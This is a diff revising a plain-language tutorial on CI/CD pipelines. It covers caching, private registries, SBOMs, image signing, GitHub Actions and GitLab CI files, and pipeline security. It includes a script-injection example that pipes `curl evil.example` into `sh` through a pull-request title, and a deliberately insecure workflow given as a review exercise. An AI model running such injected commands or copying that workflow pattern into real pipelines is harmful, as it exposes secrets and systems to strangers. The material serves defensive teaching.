@@ -126,7 +126,7 @@ Programs for the browser break rule 3, because their settings are baked in durin
 
 | Step | Question | Typical time |
 | --- | --- | --- |
-| Format, lint | Is it readable? | Seconds |
+| Format, lint | Is it readable? A *linter* searches the text of the program for typical mistakes, without running it | Seconds |
 | Unit tests | Are the parts right? | Seconds to minutes |
 | Package scan | Do we use packages with known holes? | Seconds |
 | Build of the image | Does it build on an empty machine? | Minutes |
@@ -157,9 +157,18 @@ A second build on your laptop needs two seconds, because all layers are there. T
 | Go | `~/go/pkg/mod`, `~/.cache/go-build` | `go build` |
 | Rust | `~/.cargo/registry`, `target` | `cargo build --locked` |
 
+A cache with a finished key is **never changed again**. So a fixed key such as `maven` keeps the files of the first day for ever. That is why the hash belongs into the key. In GitHub Actions:
+
+```yaml
+key: maven-${{ runner.os }}-${{ hashFiles('**/pom.xml') }}
+restore-keys: maven-${{ runner.os }}-
+```
+
+If the exact key does not exist, `restore-keys` takes the newest cache whose name begins like this. Then only the few new packages must be loaded.
+
 Do not cache the finished folder `node_modules`. It contains machine code for one system and one version of Node.js. The downloads are safe, the result is not.
 
-**The cache for layers** keeps the steps of the Dockerfile. BuildKit can store it in the registry:
+**The cache for layers** keeps the steps of the Dockerfile. **BuildKit** is the part of Docker that does the building. `docker buildx` is its command. It can have several *builders*, each with its own cache. A normal `docker build` simply uses the first one. BuildKit can store its cache in the registry:
 
 ```bash norun
 docker buildx build \
@@ -178,6 +187,8 @@ docker buildx build \
 On GitHub, `type=gha` uses GitHub's own cache.
 
 A third kind is `RUN --mount=type=cache` in the Dockerfile. It lives inside of the builder. On an empty runner, it is empty too. It helps on your laptop and on runners that stay.
+
+**Many programs in one repository** (*monorepo*): build only what has changed. In GitHub, `on: push: paths:` starts a workflow only for certain folders. The trap: a change in a shared library or in the pipeline itself touches all programs, but no single folder. So put these paths into every list, and build everything once each night. Tools such as Nx, Turborepo, Bazel and Gradle know by themselves what depends on what.
 
 **Before you build a cache, measure.** Loading a cache of 2 GB can need longer than the download that it saves.
 
@@ -200,6 +211,10 @@ Where each language looks up the address:
 | npm, pnpm | `.npmrc` | `E401`, but often `E404 Not Found` |
 | Composer | `auth.json` or `COMPOSER_AUTH` | `HTTP 401`, `403` or `404` |
 | Bundler | `BUNDLE_HOST__NAME` variable | `Authentication is required` |
+
+Two traps of Maven: the `<id>` of the `<server>` in `settings.xml` must be **the same** as the `<id>` of the repository or mirror. Otherwise Maven sends no login, without a word, and you get 401. The password can come from a variable: `${env.NEXUS_PASSWORD}`. And `maven-default-http-blocker` in an error means: the address begins with `http://`. Maven refuses it, because somebody on the way could exchange the file. Use HTTPS, and do not switch the guard off.
+
+**A build without internet** needs more than the packages. Often forgotten: base images, `apt`, the wrapper programs `mvnw` and `gradlew`, programs that npm packages load during the installation, fonts of Next.js, the list of holes of the scanner. Build once with a blocked network, and read which address is asked for next.
 
 :::note[404 can mean "not allowed"]
 Many servers answer "not found" to a stranger, so as not to betray that something is there. If a private package is "missing", check the login first.
@@ -233,9 +248,10 @@ Every normal image has holes on the list. If each of them stops the pipeline, so
 3. **Scan again each night** what is running. The image does not change, but the list of known holes does. An image that was clean on Monday can be on the list on Friday.
 4. **Let a bot make the updates** (Renovate, Dependabot). Its pull requests go through the same tests.
 
-An **SBOM** (*software bill of materials*) is the list of everything in an image, like the ingredients on a jar of jam. The day a hole such as "Log4Shell" is on the news, you search in the lists instead of in forty repositories. The usual formats are **CycloneDX** and **SPDX**.
+An **SBOM** (*software bill of materials*) is the list of everything in an image, like the ingredients on a jar of jam. The day a hole such as "Log4Shell" is on the news, you search in the lists instead of in forty repositories. The usual formats are **CycloneDX** and **SPDX**. The list must also contain the packages of the languages, not only those of the system. OpenSSL for example hides in several places: in the system, **inside** of the program `node`, and in Python packages such as `cryptography`. Go and Java usually bring their own code for this.
 
-A **signature** (tool: `cosign`) proves that the image comes from your pipeline. **Provenance** says from which commit and by which workflow it was built. A cluster can be told to run only signed images.
+A **signature** (tool: `cosign`) proves that the image comes from your pipeline. No key must be stored for it: the job shows its identity card (OIDC, see below), gets a certificate for some minutes, and the signature is written into a public book. In the cluster, a guard such as **Kyverno** checks two things: is there a signature, and is it from **our** repository and workflow? A signature alone means little, because everybody can sign something. **Provenance** says from which commit and by which workflow it was built. 
+**Why does the same commit give another digest today?** Even with fixed versions: files carry the time of the build. `SOURCE_DATE_EPOCH` sets one fixed time. If two people get the same digest from one commit, anybody can prove that the image really comes from this source (*reproducible build*).
 
 ### A pipeline that cannot be misused
 
@@ -253,7 +269,21 @@ shield | Two worlds | Jobs for foreign pull requests get no secrets
 - **Pin.** `uses: docker/login-action@<40 characters> # v4.0.0`. Renovate and Dependabot can update it and also the comment.
 - **Few rights.** In GitHub Actions, `permissions:` at the top, and more only in the job that needs it.
 - **Short keys.** With **OIDC**, GitHub or GitLab gives the job a signed identity card: "I am the workflow `deliver` in the repository `prices`, branch `main`". AWS, Azure and Google Cloud exchange it for a login of some minutes. There is no password that could be stolen from the settings.
-- **Two worlds.** With the event `pull_request`, code from a fork gets no secrets. The event `pull_request_target` runs **with** secrets. Whoever fetches the foreign code in it, has opened the door. Since June 2026, `actions/checkout` refuses this by default.
+- **Two worlds.** A **fork** is a copy of your repository that belongs to somebody else. On GitHub, any stranger can make one of a public repository, change it, and ask you with a pull request to take the change. Your pipeline then tests **the code of a stranger**:
+
+```scene
+title Whose code, and which keys?
+s bad 0,1 "Stranger" "changes the tests"
+f folder 33,1 "Fork" "their copy"
+a gear 70,0 "pull_request" "no secrets"
+b key 70,2 "pull_request_target" "with secrets"
+p server 100,2 "Production"
+step The stranger writes a command into a test: "send me all passwords". Then they open a pull request. | s>f "change" red | hi s
+step With `pull_request`, the job runs this code, but it has no secrets. There is nothing to send. | f>a "code" red | hi a
+step `pull_request_target` runs with your secrets. If this job fetches the code of the fork and starts it, the passwords are gone. | f>b "code" red ; b>p "all keys" red | hi b
+```
+
+  `pull_request_target` is made for small tasks such as labels, and must never start code from the pull request. Since June 2026, `actions/checkout` refuses to fetch it there by default.
 - **No text from outside in a command.** `run: echo "${{ github.event.pull_request.title }}"` is dangerous, because the title is put into the script before the shell reads it. A title such as `"; curl evil.example | sh; "` is then a command. Give it as a variable with `env:`, and write `"$TITLE"`.
 - **Own runners** for public repositories are a bad idea: strangers run commands in your network.
 
@@ -295,8 +325,67 @@ jobs:
 | `needs: check` | Wait for this job, and only start if it was good |
 | `if: github.event_name == 'push'` | Only for pushes, not for pull requests |
 | `environment: production` | Own secrets, and if set, a person must approve |
-| `concurrency` | Only one at a time. An old run waits or is cancelled |
-| `outputs` | Hands a value, such as the digest, to the next job |
+| `concurrency` | Only one at a time. The **new** run waits. With `cancel-in-progress: true`, the old one is stopped instead |
+
+The usual rights in `permissions`:
+
+| Right | For |
+| --- | --- |
+| `contents: read` | Fetch the code. With `write`, change it |
+| `packages: write` | Push an image to `ghcr.io`. To pull it, `read` |
+| `id-token: write` | Get the identity card for OIDC |
+| `pull-requests: write` | Write comments into pull requests |
+
+### From the test to production
+
+The second half of the same file builds the image and deploys it. You find the complete one in the lab, `start/.github/workflows/deliver.yml`. Here are the lines that count:
+
+```yaml
+  build:
+    needs: check
+    if: github.event_name == 'push'
+    runs-on: ubuntu-24.04
+    permissions:
+      contents: read
+      packages: write
+    outputs:
+      digest: ${{ steps.image.outputs.digest }}
+    steps:
+      - uses: actions/checkout@v7
+      - uses: docker/login-action@v4
+        with:
+          registry: ghcr.io
+          username: ${{ github.actor }}
+          password: ${{ secrets.GITHUB_TOKEN }}
+      - id: image
+        uses: docker/build-push-action@v7
+        with:
+          push: true
+          tags: ghcr.io/${{ github.repository }}:${{ github.sha }}
+
+  production:
+    needs: [build, test-stage]
+    runs-on: [self-hosted, prices]
+    environment: production
+    concurrency: deploy-production
+    steps:
+      - uses: actions/checkout@v7
+      - run: ./deploy.sh prod "ghcr.io/${{ github.repository }}@${{ needs.build.outputs.digest }}"
+```
+
+**`${{ ... }}`** is a gap in the text. GitHub fills it in **before** the shell sees the line. `github.sha` is the commit, `github.repository` the name `owner/repository`, `secrets.NAME` a secret.
+
+**How does the digest get from one job into the other?** Each job has its own machine, so a file is not enough. It goes in three small steps:
+
+1. The step that builds gets a name: `id: image`. It writes down a value called `digest`.
+2. The job hands it out: `outputs:` with `digest: ${{ steps.image.outputs.digest }}`. Read: from my steps, the one named `image`, its value `digest`.
+3. The next job says `needs: build` and reads `${{ needs.build.outputs.digest }}`.
+
+A step of your own writes such a value with `echo "digest=sha256:..." >> "$GITHUB_OUTPUT"`.
+
+**Where does the deployment run?** `deploy.sh` starts a container on the machine **where the script runs**. On a machine of GitHub, everything would be green, and a minute later the machine is thrown away, together with your new service. So these jobs need a runner on the target server: `runs-on: [self-hosted, prices]` takes your own runner with the label `prices`. Do this only with a private repository. The other ways: the job goes to the server with SSH, or it tells the cloud or the cluster what should run there.
+
+**Several repositories, one pipeline.** Do not copy the file forty times. GitHub has *reusable workflows* (`on: workflow_call`, called with `uses: bluecup/pipelines/.github/workflows/deliver.yml@v3`), GitLab has `include:` and components, Jenkins has shared libraries. Give them versions, and try a new version with one team first.
 
 ### The same in GitLab CI, and others
 
@@ -310,6 +399,83 @@ jobs:
 | `environment` with approval | `when: manual`, protected environments | `input` |
 | `actions/cache` | `cache:` | Plugins |
 | `upload-artifact` | `artifacts:` | `archiveArtifacts` |
+
+`tags` in GitLab has nothing to do with the tags of images. It chooses the runner that has this label. `image` is the container in which the job runs.
+
+A short `.gitlab-ci.yml` (the complete one is in the lab, `start/.gitlab-ci.yml`):
+
+```yaml
+stages: [check, build, production]
+
+check:
+  stage: check
+  image: node:24-slim
+  script:
+    - npm ci
+    - npm test
+
+build:
+  stage: build
+  image: docker:29
+  services: [docker:29-dind]
+  rules:
+    - if: $CI_COMMIT_BRANCH == $CI_DEFAULT_BRANCH
+  script:
+    - echo "$CI_REGISTRY_PASSWORD" | docker login -u "$CI_REGISTRY_USER" --password-stdin "$CI_REGISTRY"
+    - docker build -t "$CI_REGISTRY_IMAGE:$CI_COMMIT_SHA" --metadata-file build.json --push .
+    - ./write-release.sh
+  artifacts:
+    reports:
+      dotenv: release.env
+
+deploy-production:
+  stage: production
+  tags: [prices]
+  environment: production
+  resource_group: production
+  rules:
+    - if: $CI_COMMIT_BRANCH == $CI_DEFAULT_BRANCH
+      when: manual
+  script: ./deploy.sh prod "$RELEASE"
+```
+
+| Line | Meaning |
+| --- | --- |
+| `stages` | The order. All jobs of one stage run at the same time |
+| `$CI_...` | Variables that GitLab sets by itself: the commit, the address of the registry, a login for this job |
+| `services: [docker:29-dind]` | A second container with a Docker server, because the job itself has none |
+| `rules` with `if` | Only for the main branch |
+| `dotenv: release.env` | The file has a line `RELEASE=...@sha256:...`. Later jobs get it as a variable. So the digest travels |
+| `tags: [prices]` | Our own runner on the target server, for the same reason as above |
+| `resource_group` | Only one deployment at a time |
+| `when: manual` | Waits until a person presses the button |
+
+(In our lab file, the lines that write `release.env` stand directly in `script`. `write-release.sh` only stands for them here.)
+
+**Find the dangerous lines.** Somebody sends you this for a review. There are four:
+
+```yaml
+on: pull_request_target
+permissions: write-all
+jobs:
+  test:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: somebody/setup-tool@v1
+      - run: echo "Testing ${{ github.event.pull_request.title }}"
+```
+
+<details>
+<summary>The four lines</summary>
+
+1. `pull_request_target`: runs with secrets, started by strangers.
+2. `write-all`: the automatic password may do everything.
+3. `somebody/setup-tool@v1`: a foreign action with a label that can move. Use the full commit hash.
+4. The title in `run`: text of a stranger becomes a command. Give it with `env:`.
+
+`ubuntu-latest` is not dangerous, but some day it surprises you.
+
+</details>
 
 `cache` and `artifacts` are different things. A **cache** may be missing, everything must still work. An **artifact** is a result that you need.
 
@@ -325,9 +491,15 @@ Not everything ends as an image. Android, iPhone and Windows programs are **sign
 
 1. **Measure.** The page of the last run shows the time of each step: download of the packages 4 minutes, tests 5, image 7, deployment 2, rest 1.
 2. **Packages.** There is no cache. One line, `cache: maven` in `actions/setup-java`, saves 3.5 minutes.
-3. **Image.** The Dockerfile calls Maven again, with its own download. The jar was already built and tested. The image now takes the finished jar and copies its layers, as in [Java applications](/programming/deploying/05-java-applications/). 7 minutes become 40 seconds.
-4. **Tests.** Nobody waits for them if they run beside the build of the image. So: two jobs at the same time, and the deployment needs both.
-5. **Result:** about 7 minutes. The slowest part is now the tests, and this is the right place for the time.
+3. **Image.** The Dockerfile calls Maven again, with its own download. But a jar was already built before the tests. Now a first job `package` makes the jar without tests (`mvn -B package -DskipTests`, half a minute with the cache) and stores it with `upload-artifact`. The job `image` fetches it with `download-artifact` and only copies its layers, as in [Java applications](/programming/deploying/05-java-applications/). 7 minutes become 40 seconds.
+4. **Tests.** They run in their own job **beside** the image, and not before it. So the 40 seconds disappear behind the 5 minutes of the tests. The deployment needs both jobs.
+5. **Result:** half a minute for the jar, 5 for the tests, 2 for the deployment, 1 for the rest: about 8 and a half minutes. The slowest part is now the tests, and this is the right place for the time.
+
+```bars
+title Minutes, before and after
+Before | 19 | 19 minutes | orange
+After | 8.5 | 8.5 minutes | green
+```
 
 Notice that the most expensive thing was not slow. It was done twice.
 
@@ -358,7 +530,38 @@ git log --oneline
 
 A registry is only a web server with a few addresses. `/v2/_catalog` lists the images. There is one: the setup has put a copy of the base image there, as a company would do.
 
-**2. Read the pipeline.** It is a shell script. A workflow file would call the same commands.
+**2. Read the Dockerfile and the pipeline.** First the Dockerfile. It has three stages:
+
+```bash
+cat Dockerfile
+```
+
+```text
+ARG BASE=localhost:8170/base/node:24-slim
+
+FROM ${BASE} AS deps
+WORKDIR /app
+COPY package.json package-lock.json ./
+RUN npm ci
+
+FROM deps AS test
+COPY . .
+CMD ["npm", "test"]
+
+FROM ${BASE}
+WORKDIR /app
+ENV NODE_ENV=production
+COPY --from=deps /app/node_modules ./node_modules
+COPY server.js prices.json package.json ./
+ARG COMMIT=unknown
+ENV COMMIT=${COMMIT}
+USER node
+CMD ["node", "server.js"]
+```
+
+The new idea is the stage `test`. It takes the finished packages from `deps`, adds the whole code with the tests, and its command runs them. The last stage begins again with the clean base image and copies only what it needs, so no test gets into production. `BASE` is the address of the base image, here our own registry.
+
+The pipeline is a shell script. A workflow file would call the same commands.
 
 ```bash
 tail -n +3 pipeline.sh
@@ -401,7 +604,12 @@ echo "commit $COMMIT is ready for production"
 | `set -euo pipefail` | Stop at the first error (`-e`), also for a variable that is not set (`-u`), and also for an error in the middle of a pipe (`pipefail`) |
 | `git rev-parse --short HEAD` | The short number of the current commit |
 | `--target test` | Only build up to the stage `test` in the Dockerfile |
+| `npm test --silent -- ...` | `--silent` hides the lines of npm itself. Everything after the lonely `--` goes to the test program and not to npm |
 | `--test-reporter=dot` | One dot for each good test, an `X` for a bad one |
+| `-v bluecup-trivy:/root/.cache` | Keeps the list of known holes in a volume. The first run loads it and needs longer |
+| `fs ... /src` | Scan a folder. For an image, the word is `image` |
+| `--scanners vuln` | Search only for known holes, not for passwords or bad settings |
+| `--quiet` | No progress messages |
 | `--ignore-unfixed --exit-code 1` | End with an error, but only for holes that have a repair |
 | `--template "$LINES"` | Print one short line for each hole, instead of a wide table |
 | `--metadata-file build.json` | Docker writes the digest of the new image into this file |
@@ -448,7 +656,7 @@ prices, commit 1d19e69, stage test
 commit 1d19e69 is ready for production
 ```
 
-(`-u` makes the files belong to you and not to root. `--package-lock-only` changes only the two package files, and installs nothing.)
+(`-u` makes the files belong to you and not to root. `--package-lock-only` changes only the two package files, and installs nothing. `git commit -qam "..."` are three options: `-a` takes all changed files that Git already knows, `-q` is silent, `-m` gives the message.)
 
 **5. To production.** The same digest, another stage:
 
@@ -545,6 +753,8 @@ runner
 #12 [stage-2 4/4] COPY server.js prices.json package.json ./
 ```
 
+`#9` is the number of the step, and it only counts up. `[deps 3/4]` means: stage `deps`, the third of its four lines. The last stage has no name in the Dockerfile, so it is called `stage-2`: the third stage, counted from 0. The stage `test` does not appear, because the last one does not need it.
+
 Now throw the runner away, and take a new one:
 
 ```bash
@@ -571,7 +781,7 @@ runner removed
 
 Everything is `CACHED`, though the machine is new. The layers came from the registry.
 
-**9. The list of ingredients.**
+**9. The list of ingredients.** (`--network host` lets the scanner reach the registry at `localhost`.)
 
 ```bash
 docker run --rm --network host -v bluecup-trivy:/root/.cache aquasec/trivy:0.77.0 \
@@ -653,7 +863,7 @@ There are four faults: three in the pipeline and one in the program. Change file
 <details>
 <summary>Hint</summary>
 
-Ask at each step: how would I notice if this had failed? And look at the first line of the answer of `curl http://localhost:8173/`.
+Ask at each step: how would I notice if this had failed? As soon as something answers: which commit does `curl http://localhost:8173/` name, and which one has the pipeline built?
 
 </details>
 
